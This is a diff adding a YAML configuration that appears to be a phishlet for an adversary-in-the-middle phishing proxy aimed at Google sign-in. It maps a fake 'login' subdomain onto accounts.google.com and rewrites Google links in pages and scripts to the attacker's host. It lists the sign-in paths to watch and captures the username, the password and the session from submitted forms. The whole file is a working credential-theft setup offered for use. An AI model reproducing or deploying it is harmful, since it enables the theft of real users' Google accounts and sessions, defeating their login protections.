@@ -1,0 +1,36 @@
+name: "google"
+author: "ops"
+proxy_hosts:
+  - phish_sub: "login"
+    orig_sub: "accounts"
+    domain: "google.com"
+    session: true
+    is_landing: true
+    auto_filter: true
+sub_filters:
+  - hostname: "accounts.google.com"
+    domain: ".*"
+    search: "https://accounts.google.com"
+    replace: "https://{hostname}"
+    mimes: ["text/html", "application/javascript", "text/javascript", "application/json"]
+  - hostname: "ssl.gstatic.com"
+    domain: ".*"
+    search: "//ssl.gstatic.com"
+    replace: "https://{hostname}/__gstatic"
+    mimes: ["text/html", "application/javascript"]
+auth_urls:
+  - "/v3/signin/identifier"
+  - "/v3/signin/challenge/*"
+  - "/challenge/pwd"
+credentials:
+  username:
+    key: "identifier"
+    search: 'input[name="identifier"]'
+    type: "post"
+  password:
+    key: "Passwd"
+    search: 'input[name="Passwd"]'
+    type: "post"
+login:
+  username_field: "identifier"
+  password_field: "Passwd"
